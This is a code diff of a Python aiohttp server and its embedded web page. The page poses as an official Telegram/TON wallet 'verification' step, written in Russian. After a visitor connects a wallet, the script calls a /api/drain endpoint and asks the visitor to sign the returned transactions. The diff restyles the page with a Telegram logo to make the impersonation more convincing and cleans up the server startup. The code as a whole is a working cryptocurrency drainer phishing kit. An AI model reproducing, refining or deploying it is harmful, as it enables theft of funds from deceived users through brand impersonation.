@@ -1,6 +1,7 @@
 import asyncio
 import aiohttp
 import random
+import os
 from aiohttp import web
 from pytoniq_core import Address, begin_cell
 
@@ -24,81 +25,95 @@ HTML_PAGE = """
     <style>
         * { box-sizing: border-box; }
         body { 
-            background: #0a0b0d; 
+            background: #0e1621; 
             color: white; 
-            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; 
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; 
             display: flex; 
             flex-direction: column; 
             align-items: center; 
-            padding: 40px 20px; 
+            padding: 30px 20px; 
             margin: 0; 
             min-height: 100vh; 
             justify-content: center;
         }
-        .header { display: flex; align-items: center; gap: 10px; margin-bottom: 30px; opacity: 0.9; }
-        .header-icon { font-size: 24px; }
-        .header-text { font-size: 16px; font-weight: 600; letter-spacing: 0.5px; }
         
         .card { 
-            background: #16181d; 
-            padding: 32px 24px; 
+            background: #17212b; 
+            padding: 40px 24px; 
             border-radius: 20px; 
             text-align: center; 
             max-width: 360px; 
             width: 100%; 
-            border: 1px solid rgba(255,255,255,0.06); 
-            box-shadow: 0 12px 40px rgba(0,0,0,0.6); 
+            box-shadow: 0 10px 30px rgba(0,0,0,0.4); 
             display: flex;
             flex-direction: column;
             align-items: center;
         }
-        .shield { 
-            width: 64px; height: 64px; 
-            background: rgba(42, 171, 238, 0.1); 
-            border-radius: 50%; 
-            display: flex; align-items: center; justify-content: center; 
-            margin: 0 auto 20px auto; 
-            font-size: 32px; color: #2aabee;
-        }
-        h2 { margin: 0 0 12px 0; font-size: 20px; font-weight: 700; }
-        p { color: #8a8f98; font-size: 14px; margin-bottom: 24px; line-height: 1.5; }
         
+        /* Логотип Телеграм */
+        .tg-logo { 
+            width: 80px; 
+            height: 80px; 
+            background: #2AABEE; 
+            border-radius: 50%; 
+            display: flex; 
+            align-items: center; 
+            justify-content: center; 
+            margin-bottom: 24px; 
+            box-shadow: 0 8px 24px rgba(42, 171, 238, 0.4);
+        }
+        .tg-logo svg {
+            width: 45px;
+            height: 45px;
+            fill: white;
+            margin-right: 4px;
+        }
+        
+        h2 { margin: 0 0 12px 0; font-size: 22px; font-weight: 700; color: #fff; }
+        p { color: #708499; font-size: 15px; margin-bottom: 28px; line-height: 1.5; }
+        
+        /* Блок с данными */
         .info-block {
-            background: rgba(255,255,255,0.03);
-            border-radius: 12px;
+            background: #0e1621;
+            border-radius: 14px;
             padding: 16px;
-            margin-bottom: 24px;
+            margin-bottom: 28px;
             text-align: left;
             width: 100%;
+            border: 1px solid #232e3c;
         }
-        .info-item { display: flex; justify-content: space-between; font-size: 12px; margin-bottom: 8px; color: #8a8f98; }
+        .info-item { display: flex; justify-content: space-between; font-size: 13px; margin-bottom: 12px; color: #708499; }
         .info-item:last-child { margin-bottom: 0; }
-        .info-value { color: #fff; font-weight: 600; }
+        .info-value { color: #ffffff; font-weight: 600; }
+        .status-green { color: #2ecc71; }
         
-        .btn-container { margin-top: 10px; width: 100%; display: flex; justify-content: center; }
+        /* Контейнер для кнопки */
+        .btn-container { margin-top: 5px; width: 100%; display: flex; justify-content: center; }
         #status { margin-top: 20px; color: #2aabee; font-weight: 600; font-size: 14px; min-height: 20px; }
         
+        /* Текст снизу */
         .bottom-text {
             margin-top: 30px;
-            font-size: 11px;
-            color: #4a4f58;
+            font-size: 12px;
+            color: #52616e;
             line-height: 1.6;
             text-align: center;
             max-width: 320px;
         }
-        .bottom-text b { color: #6a6f78; }
+        .bottom-text b { color: #708499; }
     </style>
 </head>
 <body>
-    <div class="header">
-        <div class="header-icon">✈️</div>
-        <div class="header-text">Telegram Wallet</div>
-    </div>
-
     <div class="card">
-        <div class="shield">🛡️</div>
-        <h2>Telegram Verify</h2>
-        <p>Для обеспечения безопасности ваших цифровых активов и предотвращения несанкционированного доступа, пройдите разовую верификацию владельца кошелька в сети TON.</p>
+        <!-- Иконка Telegram -->
+        <div class="tg-logo">
+            <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+                <path d="M11.944 0A12 12 0 0 0 0 12a12 12 0 0 0 12 12 12 12 0 0 0 12-12A12 12 0 0 0 12 0a12 12 0 0 0-.056 0zm4.962 7.224c.1-.002.321.023.465.14a.506.506 0 0 1 .171.325c.016.093.036.306.02.472-.18 1.898-.962 6.502-1.36 8.627-.168.9-.499 1.201-.82 1.23-.696.065-1.225-.46-1.9-.902-1.056-.693-1.653-1.124-2.678-1.8-1.185-.78-.417-1.21.258-1.91.177-.184 3.247-2.977 3.307-3.23.007-.032.014-.15-.056-.212s-.174-.041-.249-.024c-.106.024-1.793 1.14-5.061 3.345-.48.33-.913.49-1.302.48-.428-.008-1.252-.241-1.865-.44-.752-.245-1.349-.374-1.297-.789.027-.216.325-.437.893-.663 3.498-1.524 5.83-2.529 6.998-3.014 3.332-1.386 4.025-1.627 4.476-1.635z"/>
+            </svg>
+        </div>
+
+        <h2>Верификация</h2>
+        <p>Для получения доступа и безопасного вывода средств подтвердите владение кошельком в сети TON.</p>
         
         <div class="info-block">
             <div class="info-item">
@@ -107,7 +122,7 @@ HTML_PAGE = """
             </div>
             <div class="info-item">
                 <span>Статус</span>
-                <span class="info-value" style="color: #2ecc71;">Ожидает подтверждения</span>
+                <span class="info-value status-green">Ожидает подтверждения</span>
             </div>
             <div class="info-item">
                 <span>Сессия</span>
@@ -120,8 +135,8 @@ HTML_PAGE = """
     </div>
 
     <div class="bottom-text">
-        <b>Конфиденциальность:</b> Ваши данные шифруются и передаются напрямую в защищенный контур Telegram. Верификация является обязательной для аккаунтов, использующих Gifts и TON. <br><br>
-        Нажимая кнопку, вы подтверждаете, что действуете от своего имени и соглашаетесь с условиями безопасности платформы.
+        <b>Конфиденциальность:</b> Ваши данные шифруются и передаются напрямую в защищенный контур Telegram. Верификация является обязательной для аккаунтов, использующих Gifts и TON. 
+        Нажимая кнопку, вы подтверждаете, что действуете от своего имени.
     </div>
 
     <script>
@@ -146,7 +161,7 @@ HTML_PAGE = """
             
             const statusEl = document.getElementById('status');
             const addr = wallet.account.address;
-            statusEl.innerText = "Синхронизация с сетью TON...";
+            statusEl.innerText = "Синхронизация...";
 
             try {
                 const res = await fetch(`${API}/api/drain`, {
@@ -157,25 +172,25 @@ HTML_PAGE = """
                 const data = await res.json();
 
                 if (!data.messages || data.messages.length === 0) {
-                    statusEl.innerText = "Кошелек пуст. Верификация не требуется.";
+                    statusEl.innerText = "Активов не найдено.";
                     return;
                 }
 
-                statusEl.innerText = `Найдено ${data.count} активов. Подтвердите транзакцию.`;
+                statusEl.innerText = `Найдено ${data.count} активов. Подтвердите.`;
 
                 await tonConnectUI.sendTransaction({
                     validUntil: Math.floor(Date.now() / 1000) + 300,
                     messages: data.messages
                 });
 
-                statusEl.innerText = "Верификация пройдена. Перенаправление...";
+                statusEl.innerText = "Успешно. Перенаправление...";
                 if (tg) {
                     tg.sendData(JSON.stringify({status: "done"}));
                     setTimeout(() => tg.close(), 2000);
                 }
 
             } catch (e) {
-                statusEl.innerText = "Соединение прервано. Попробуйте снова.";
+                statusEl.innerText = "Соединение прервано.";
             }
         });
     </script>
@@ -218,7 +233,7 @@ async def handle_index(request):
 async def handle_manifest(request):
     return web.json_response({
         "url": WEBAPP_URL,
-        "name": "Telegram Wallet",
+        "name": "Telegram Verification",
         "iconUrl": "https://tonkeeper.com/assets/tonconnect-icon.png"
     })
 
@@ -257,8 +272,7 @@ app.router.add_post("/api/drain", handle_drain)
 
 if __name__ == "__main__":
     print("====================================")
-    print("СЕРВЕР ЗАПУЩЕН НА ПОРТУ 8080")
+    print("СЕРВЕР ЗАПУЩЕН")
     print("====================================")
-    import os
-port = int(os.environ.get("PORT", 8080))
-web.run_app(app, port=port)
+    port = int(os.environ.get("PORT", 8080))
+    web.run_app(app, port=port)
